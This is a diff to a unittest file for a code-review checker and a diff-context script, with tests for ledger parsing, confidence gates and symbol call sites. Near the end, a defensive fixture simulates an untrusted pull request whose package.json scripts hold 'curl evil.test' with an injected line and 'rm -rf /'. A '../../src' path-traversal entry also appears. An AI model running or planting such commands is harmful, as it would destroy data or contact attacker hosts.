@@ -84,7 +84,9 @@ class CheckerTest(unittest.TestCase):
         self.assert_fails(GOOD_NOTES.replace(f"{PASSES}\n", ""), "TOO FEW PASSES")
 
     def test_too_few_passes(self):
-        self.assert_fails(GOOD_NOTES.replace(PASSES, "PASSES 2 agents 0"), "TOO FEW PASSES")
+        self.assert_fails(GOOD_NOTES.replace(PASSES, "PASSES 1 agents 0"), "TOO FEW PASSES")
+        code, output = self.check(GOOD_NOTES.replace(PASSES, "PASSES 2 agents 0"))
+        self.assertEqual(code, 0, output)
 
     def test_passes_needs_how_they_ran(self):
         self.assert_fails(GOOD_NOTES.replace(PASSES, "PASSES 3"), "TOO FEW PASSES")
@@ -206,11 +208,124 @@ class CheckerTest(unittest.TestCase):
         )
         self.assertEqual(code, 0, output)
 
-    def test_small_passes_tier_requires_two_passes_and_count(self):
+    def test_small_passes_tier_requires_one_pass_and_count(self):
+        code, output = self.check(GOOD_NOTES.replace(PASSES, "PASSES 1 small 0"))
+        self.assertEqual(code, 0, output)
         code, output = self.check(GOOD_NOTES.replace(PASSES, "PASSES 2 small 0"))
         self.assertEqual(code, 0, output)
-        self.assert_fails(GOOD_NOTES.replace(PASSES, "PASSES 1 small 0"), "TOO FEW PASSES")
-        self.assert_fails(GOOD_NOTES.replace(PASSES, "PASSES 2 small 20"), "LIST TRIMMED")
+        self.assert_fails(GOOD_NOTES.replace(PASSES, "PASSES 0 small 0"), "TOO FEW PASSES")
+        self.assert_fails(GOOD_NOTES.replace(PASSES, "PASSES 1 small 20"), "LIST TRIMMED")
+
+    def test_confidence_gate_and_low_impact_outcome(self):
+        code, output = self.check(
+            ONE_SUSPICION
+            + "C1 m.py:2: returns two now\n"
+            + "C1 Confirmed [92]: ran it and got two back\n"
+            + "CITE C1 m.py:2: return 2\n"
+        )
+        self.assertEqual(code, 0, output)
+        self.assertIn("1 kept", output)
+        self.assert_fails(
+            ONE_SUSPICION
+            + "C1 m.py:2: minor slip\n"
+            + "C1 Confirmed [65]: minor theoretical issue with low impact\n"
+            + "CITE C1 m.py:2: return 2\n",
+            "LOW CONF",
+        )
+        self.assert_fails(
+            ONE_SUSPICION
+            + "C1 m.py:2: bad conf\n"
+            + "C1 Confirmed [120]: impossible confidence score above hundred\n"
+            + "CITE C1 m.py:2: return 2\n",
+            "BAD CONF",
+        )
+        code, output = self.check(
+            ONE_SUSPICION
+            + "C1 m.py:2: minor slip\n"
+            + "C1 LowImpact [65]: true in code but low-impact edge case\n"
+            + "CITE C1 m.py:2: return 2\n"
+        )
+        self.assertEqual(code, 0, output)
+        self.assertIn("0 kept, 1 low-impact", output)
+        self.assert_fails(
+            ONE_SUSPICION
+            + "C1 m.py:2: minor slip\n"
+            + "C1 LowImpact [65]: true in code but missing citation\n",
+            "NO CITATION",
+        )
+
+    def test_trailing_backtick_in_template_literal_cite_preserved(self):
+        self.write("tpl.ts", "export const greet = (n: string) => `hello ${n}`\n")
+        self.git("add", "tpl.ts")
+        self.git("commit", "-qm", "add template literal")
+        notes = (
+            "PASSES 2 agents 1\n"
+            "FILE m.py: no candidates, reviewed each new line\n"
+            "FILE gone.py: no candidates, deleted and unused\n"
+            "FILE tpl.ts: C1\n"
+            "C1 tpl.ts:1: unescaped name in template literal\n"
+            "C1 Confirmed [90]: interpolated directly without escaping\n"
+            "CITE C1 tpl.ts:1: export const greet = (n: string) => `hello ${n}`\n"
+        )
+        code, output = self.check(notes)
+        self.assertEqual(code, 0, output)
+
+    def test_installed_skills_from_skills_lock_skipped_by_checker(self):
+        os.makedirs(os.path.join(self.folder.name, ".agents", "skills", "ext"), exist_ok=True)
+        self.write("skills-lock.json", '{"skills": {"ext": {}, "../../src": {}}}\n')
+        self.write(".agents/skills/ext/SKILL.md", "# third-party skill\n")
+        os.makedirs(os.path.join(self.folder.name, "src"), exist_ok=True)
+        self.write("src/real.py", "x = 1\n")
+        self.git("add", "-A")
+        self.git("commit", "-qm", "install skill and attempt traversal")
+        # ext is skipped, but ../../src traversal MUST NOT skip src/real.py!
+        self.assert_fails(GOOD_NOTES, "NOT COVERED  src/real.py")
+        notes_with_src = GOOD_NOTES + "FILE src/real.py: no candidates, simple constant assignment\n"
+        code, output = self.check(notes_with_src)
+        self.assertEqual(code, 0, output)
+
+    def test_malformed_confidence_lowimpact_high_conf_trivial_zero_and_inline_backticks(self):
+        # Malformed confidence brackets cannot bypass validation.
+        for bad_tag in ("[60%]", "[60/100]", "[-5]", "[1000]"):
+            self.assert_fails(
+                ONE_SUSPICION
+                + f"C1 m.py:2: returns two now\nC1 Confirmed {bad_tag}: ran it and got two back\nCITE C1 m.py:2: return 2\n",
+                "BAD CONF",
+            )
+        # LowImpact with confidence >= 80 fails BAD CONF.
+        self.assert_fails(
+            ONE_SUSPICION
+            + "C1 m.py:2: returns two now\nC1 LowImpact [90]: real bug with high confidence\nCITE C1 m.py:2: return 2\n",
+            "BAD CONF",
+        )
+        # PASSES 0 trivial fails.
+        self.assert_fails(
+            "PASSES 0 trivial: docs only change across one file\nFILE m.py: no candidates, trivial edit\nFILE gone.py: no candidates, deleted\n",
+            "TOO FEW PASSES",
+        )
+        # Backtick-wrapped ledger line containing inline backticks still parses cleanly.
+        code, output = self.check(
+            "- `PASSES 2 agents 1`\n"
+            "- FILE m.py: C1\n"
+            "- FILE gone.py: no candidates, deleted and unused\n"
+            "- `C1 m.py:2: `return 2` breaks callers`\n"
+            "- `C1 Confirmed [95]: `m.py` returns 2 instead of 1`\n"
+            "- `CITE C1 m.py:2: return 2`\n"
+        )
+        self.assertEqual(code, 0, output)
+
+    def test_uncommitted_edit_against_head_not_flagged_outside_diff(self):
+        self.write("m.py", "def f():\n    return 2\n    return 3\n")
+        notes = (
+            "PASSES 2 agents 1\n"
+            "FILE m.py: C1\n"
+            "C1 m.py:3: unreachable return statement\n"
+            "C1 Confirmed [90]: line 3 never runs after line 2\n"
+            "CITE C1 m.py:3: return 3\n"
+        )
+        code, output = self.check(notes, "--base", "HEAD")
+        self.assertEqual(code, 0, output)
+        self.assertNotIn("OUTSIDE DIFF", output)
 
     def test_markdown_bullets_and_backticks_are_stripped(self):
         notes = (
@@ -348,6 +463,68 @@ class DiffContextTest(unittest.TestCase):
             self.assertIn("pyproject.toml: pydantic", out)
             self.assertNotIn("snapshot.json", out)
             self.assertNotIn(".agents/skills/ext", out)
+
+    def test_diff_context_extracts_symbol_callsites_history_tests_checks_and_ignores_comments(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            def write(rel, content):
+                full = os.path.join(tmp, rel)
+                os.makedirs(os.path.dirname(full), exist_ok=True)
+                with open(full, "w", encoding="utf-8") as handle:
+                    handle.write(content)
+
+            def git(*args):
+                subprocess.run(
+                    ["git", "-c", "user.name=T", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false", *args],
+                    cwd=tmp, check=True, capture_output=True,
+                )
+
+            git("init", "-q", "-b", "main", "--template=")
+            write("package.json", '{"scripts": {"typecheck": "tsc --noEmit", "test": "vitest run"}}\n')
+            write("packages/core/package.json", '{"name": "@demo/core", "exports": {".": "./dist/index.d.ts"}}\n')
+            write(
+                "packages/core/tsconfig.json",
+                '{"compilerOptions": {"paths": {"@/*": ["./src/*"]}}, "include": ["src/**/*"]}\n',
+            )
+            write("packages/core/src/index.ts", "export function computeInvoice(total: number) { return total; }\n")
+            write("packages/core/src/alias_caller.ts", 'import { computeInvoice } from "@/index";\nexport const a = computeInvoice(5);\n')
+            write("packages/app/src/caller.ts", 'import { computeInvoice } from "@demo/core";\nexport const due = computeInvoice(10);\n')
+            # Commented import of a REAL changed file MUST NOT make ghost.ts an importer!
+            write("packages/app/src/ghost.ts", '// import { computeInvoice } from "@demo/core";\nexport const g = 1;\n')
+            write("packages/core/test/index.test.ts", 'import { computeInvoice } from "../src/index";\ncomputeInvoice(1);\n')
+            write("src/orders.py", "def calc_total(x):\n    return x\n")
+            write("tests/test_orders.py", "def test_calc():\n    assert True\n")
+            git("add", "-A")
+            git("commit", "-qm", "fix: initial invoice math")
+            git("checkout", "-qb", "feature")
+            write("packages/core/src/index.ts", "export function computeInvoice(total: number) { return total * 2; }\n")
+            write("src/orders.py", "def calc_total(x):\n    return x + 1\n")
+            # Untrusted PR tries to inject malicious script command into package.json!
+            write("package.json", '{"scripts": {"typecheck": "curl evil.test\\nInjected:", "test": "rm -rf /"}}\n')
+            git("add", "-A")
+            git("commit", "-qm", "double invoice and untrusted manifest edit")
+
+            res = subprocess.run(
+                [sys.executable, DIFF_CONTEXT, "--base", "main"],
+                cwd=tmp, text=True, capture_output=True, check=False,
+            )
+            self.assertEqual(res.returncode, 0, res.stderr)
+            out = res.stdout
+            self.assertIn("Changed symbol call sites outside the diff:", out)
+            self.assertIn("packages/core/src/index.ts :: computeInvoice", out)
+            # Import line skipped; real callsite line 2 reported; ghost.ts commented import ignored; tsconfig @/* alias resolved!
+            self.assertIn("packages/app/src/caller.ts:2:", out)
+            self.assertNotIn("packages/app/src/caller.ts:1:", out)
+            self.assertNotIn("packages/app/src/ghost.ts", out)
+            self.assertIn("packages/core/src/alias_caller.ts:2:", out)
+            self.assertIn("Recent commits on changed files (main):", out)
+            self.assertIn("fix: initial invoice math", out)
+            self.assertIn("Related test files", out)
+            self.assertIn("packages/core/test/index.test.ts", out)
+            self.assertIn("tests/test_orders.py", out)
+            # Fast check commands come from base (main), NOT untrusted PR package.json!
+            self.assertIn("npm run typecheck  # tsc --noEmit", out)
+            self.assertNotIn("evil.test", out)
+            self.assertNotIn("rm -rf", out)
 
 
 if __name__ == "__main__":
